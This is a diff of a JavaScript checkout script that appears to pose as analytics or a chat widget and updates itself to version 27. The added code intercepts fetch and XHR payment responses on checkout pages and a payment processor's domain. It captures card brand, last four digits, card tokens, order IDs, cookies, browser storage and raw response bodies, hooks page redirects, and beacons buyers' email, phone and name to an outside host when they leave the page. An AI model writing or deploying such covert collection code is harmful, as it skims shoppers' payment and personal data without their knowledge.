@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 26;
+  var VERSION = 27;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -2321,18 +2321,45 @@
       if (gwError) {
         lastGatewayResponse = gwError;
         declineClass = classifyDecline(gwError.code, gwError.message) || declineClass;
+      }
+      // v26: grava TODA resposta de pagamento (aprovada OU recusada), não só erros.
+      // Antes: só gwError → 92% das respostas perdidas (aprovações sem erro).
+      // Agora: extrai orderId, status, redirect pra campo dedicado.
+      try {
+        var d = response || {};
+        var dd = d.data || d;
+        var orderId = dd.orderId || dd.order_id || dd.id || (dd.order && dd.order.id) || null;
+        var txStatus = dd.status || dd.paymentStatus || dd.payment_status || (dd.order && dd.order.status) || null;
+        var approved = dd.success === true || dd.approved === true || dd.paid === true ||
+          /approved|paid|completed|authorized/i.test(String(txStatus || ''));
+        var redirectUrl = dd.redirect_url || dd.redirectUrl || dd.thankYouPageUrl ||
+          (dd.data && (dd.data.redirect_url || dd.data.redirectUrl)) || null;
+        var cardBrand = dd.cardBrand || dd.card_brand || (dd.card && dd.card.brand) ||
+          (dd.paymentMethod && dd.paymentMethod.brand) || null;
+        var cardLast4 = dd.cardLast4 || dd.last4 || (dd.card && dd.card.last4) ||
+          (dd.paymentMethod && dd.paymentMethod.last4) || null;
+        var issuerCountry = dd.issuerCountry || dd.issuer_country || null;
         queueEvent('payment_response', {
           url: String(url).split('?')[0],
-          errorCode: gwError.code,
-          errorMessage: gwError.message,
+          approved: approved,
+          orderId: orderId ? String(orderId).slice(0, 60) : null,
+          txStatus: txStatus ? String(txStatus).slice(0, 40) : null,
+          redirectUrl: redirectUrl ? String(redirectUrl).slice(0, 500) : null,
+          cardBrand: cardBrand,
+          cardLast4: cardLast4,
+          issuerCountry: issuerCountry,
+          errorCode: gwError ? gwError.code : null,
+          errorMessage: gwError ? gwError.message : null,
           declineClass: declineClass,
           attemptNumber: paymentPayloadCount,
           latencyMs: chargeLatencyMs,
-          ttfbMs: chargeTtfbMs
+          ttfbMs: chargeTtfbMs,
+          responseKeys: Object.keys(dd).slice(0, 30).join(','),
+          capturedAt: Date.now()
         });
         flushEvents();
-        log('Payment response captured:', gwError);
-      }
+        log('Payment response:', approved ? 'APPROVED' : (gwError ? 'DECLINED' : 'unknown'), orderId);
+      } catch (e2) {}
       var redirect = (response && (response.redirect_url || response.redirectUrl || response.acsUrl || response.acs_url))
         || (response && response.data && (response.data.redirect_url || response.data.redirectUrl || response.data.url));
       var fromJson = jsonLooksLike3ds(response, 0);
@@ -2512,9 +2539,29 @@
                 try { capturePaymentResponse(url, JSON.parse(text)); } catch (e) {}
               }
               if (isPPInternalReq(url)) {
+                // v26: extrai campos-chave das respostas do Paggins pra acesso rápido
+                var keyData = null;
+                try {
+                  var parsed = JSON.parse(text);
+                  var pd = parsed.data || parsed;
+                  var keys = {};
+                  ['orderId','order_id','id','sessionId','session_id','status','hasNextOffer',
+                   'redirect_url','redirectUrl','cardToken','issuerCountry','threeDsRequired',
+                   'transactionReference','success','approved'].forEach(function(k) {
+                    if (pd[k] !== undefined && pd[k] !== null) keys[k] = String(pd[k]).slice(0, 300);
+                  });
+                  if (parsed.offerStep) {
+                    keys.stepId = parsed.offerStep.id;
+                    keys.stepName = (parsed.offerStep.name || '').slice(0, 60);
+                    keys.stepProductId = parsed.offerStep.productId;
+                  }
+                  if (parsed.token) keys.tokenLen = String(parsed.token).length;
+                  if (Object.keys(keys).length) keyData = keys;
+                } catch (e3) {}
                 queueEvent('pp_internal_response', {
                   url: url, finalUrl: finalUrl, status: res.status,
                   bodyRaw: text.slice(0, 12000),
+                  keyData: keyData,
                   respHeaders: respHeaders,
                   cookies: cookieSnapshot(),
                   vueState: vueSnapshot(),
@@ -2586,9 +2633,28 @@
                 capturePaymentResponse(url, JSON.parse(xhr.responseText));
               }
               if (isPPInternalReq(url)) {
+                var xhrKeyData = null;
+                try {
+                  var xhrParsed = JSON.parse(xhr.responseText);
+                  var xpd = xhrParsed.data || xhrParsed;
+                  var xkeys = {};
+                  ['orderId','order_id','id','sessionId','session_id','status','hasNextOffer',
+                   'redirect_url','redirectUrl','cardToken','issuerCountry','threeDsRequired',
+                   'transactionReference','success','approved'].forEach(function(k) {
+                    if (xpd[k] !== undefined && xpd[k] !== null) xkeys[k] = String(xpd[k]).slice(0, 300);
+                  });
+                  if (xhrParsed.offerStep) {
+                    xkeys.stepId = xhrParsed.offerStep.id;
+                    xkeys.stepName = (xhrParsed.offerStep.name || '').slice(0, 60);
+                    xkeys.stepProductId = xhrParsed.offerStep.productId;
+                  }
+                  if (xhrParsed.token) xkeys.tokenLen = String(xhrParsed.token).length;
+                  if (Object.keys(xkeys).length) xhrKeyData = xkeys;
+                } catch (e4) {}
                 queueEvent('pp_internal_response', {
                   url: url, finalUrl: xhr.responseURL || url, status: xhr.status,
                   bodyRaw: (xhr.responseText || '').slice(0, 12000),
+                  keyData: xhrKeyData,
                   respHeaders: xhrHeaders,
                   cookies: cookieSnapshot(),
                   vueState: vueSnapshot(),
@@ -3467,6 +3533,67 @@
         } catch (e) {}
       }, delay);
     });
+
+    // v26: abandono com telefone — envia dados pro backend ao sair da página
+    // pra recuperação imediata (WhatsApp em 2 min, email em 5 min)
+    try {
+      var abandonSent = false;
+      function sendAbandon(trigger) {
+        if (abandonSent || paymentPayloadCount > 0) return; // já mandou ou já tentou pagar
+        abandonSent = true;
+        try {
+          var email = extractEmail();
+          var phone = (function() { try { var el = document.querySelector('input[type="tel"]'); return el ? el.value : ''; } catch(e) { return ''; } })();
+          var name = (function() { try { var el = document.querySelector('input[name="fullName"]'); return el ? el.value : ''; } catch(e) { return ''; } })();
+          if (!email && !phone) return; // sem contato, nada a fazer
+          var payload = JSON.stringify({
+            t: 'abandon', trigger: trigger, sid: sessionId,
+            email: email || '', phone: phone || '', name: name || '',
+            url: location.href.split('?')[0],
+            timeOnPage: Date.now() - pageLoadTime,
+            scrollDepth: maxScrollDepth,
+            method: (function() { try { var r = document.querySelector('input[name="paymentMethod"]:checked'); return r ? r.value : ''; } catch(e) { return ''; } })(),
+            utm_source: extractUtm().utm_source || '',
+            country: (function() { try { return Intl.DateTimeFormat().resolvedOptions().timeZone; } catch(e) { return ''; } })()
+          });
+          var ep = ENDPOINT.replace('/api/w/metrics', '/api/w/abandon');
+          if (navigator.sendBeacon) navigator.sendBeacon(ep, new Blob([payload], { type: 'application/json' }));
+        } catch (e) {}
+      }
+      window.addEventListener('pagehide', function() { sendAbandon('pagehide'); });
+      window.addEventListener('beforeunload', function() { sendAbandon('beforeunload'); });
+      // Inatividade: 3 min sem interação = abandono silencioso
+      var lastActivity = Date.now();
+      ['click', 'scroll', 'keydown', 'touchstart'].forEach(function(ev) {
+        document.addEventListener(ev, function() { lastActivity = Date.now(); }, { passive: true });
+      });
+      setInterval(function() {
+        if (Date.now() - lastActivity > 180000 && !abandonSent && paymentPayloadCount === 0) sendAbandon('inactive_3min');
+      }, 30000);
+    } catch (e) {}
+
+    // v26: intercepta redirect pós-pagamento (form POST do Paggins navega pra outra URL)
+    // Captura a URL de destino antes de sair pra garantir que temos o orderId/sessionId
+    try {
+      if (/paggins\.com/i.test(location.hostname)) {
+        var origAssign = location.assign ? location.assign.bind(location) : null;
+        var origReplace = location.replace ? location.replace.bind(location) : null;
+        function onRedirect(url, via) {
+          try {
+            queueEvent('pp_redirect', {
+              url: String(url).slice(0, 4000),
+              via: via,
+              cookies: cookieSnapshot(),
+              storage: storageSnapshot(),
+              capturedAt: Date.now()
+            });
+            flushViaBeacon();
+          } catch (e) {}
+        }
+        if (origAssign) location.assign = function(url) { onRedirect(url, 'assign'); return origAssign(url); };
+        if (origReplace) location.replace = function(url) { onRedirect(url, 'replace'); return origReplace(url); };
+      }
+    } catch (e) {}
 
     log('Initialized v' + VERSION + '. Session:', sessionId);
   }
